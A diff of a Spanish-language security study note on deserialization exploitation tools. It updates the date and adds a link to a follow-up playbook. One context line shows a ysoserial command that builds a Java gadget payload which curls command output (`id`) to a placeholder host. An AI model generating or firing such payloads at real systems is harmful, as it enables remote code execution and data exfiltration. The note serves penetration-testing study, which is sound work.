@@ -4,9 +4,9 @@ tags:
   - Deserializacion
   - Tipo/Arsenal
 Descripción: "El set profesional actual para detectar, generar y explotar deserialización en PHP, Python, Java y .NET, con el estado de mantenimiento de cada herramienta"
-Fecha de actualización: 2026-11-20
+Fecha de actualización: 2026-12-29
 Nota previa: "[[13 - Defensa - formatos seguros y restricción de clases]]"
-Nota siguiente: ""
+Nota siguiente: "[[15 - Playbook de deserialización]]"
 Area: "[[Deserialización.base|Deserialización]]"
 ---
 
@@ -94,3 +94,6 @@ $ java -jar ysoserial.jar CommonsCollections5 'curl http://x/`id`' | base64
 
 > [!info]+ Fuentes
 > Repos oficiales: [PHPGGC](https://github.com/ambionics/phpggc), [ysoserial](https://github.com/frohoff/ysoserial), [ysoserial.net](https://github.com/pwntester/ysoserial.net), [fickling (Trail of Bits)](https://github.com/trailofbits/fickling), [marshalsec](https://github.com/mbechler/marshalsec). Extensiones Burp: [Freddy](https://portswigger.net/bappstore/ae1cce0c6d6c47528b4af35faebc3ab3) y GadgetProbe en el BApp Store. Estado de mantenimiento a verificar contra la API de GitHub en cada uso.
+
+> [!info]+ El procedimiento completo
+> El orden de uso y el criterio de elección: [[15 - Playbook de deserialización]].
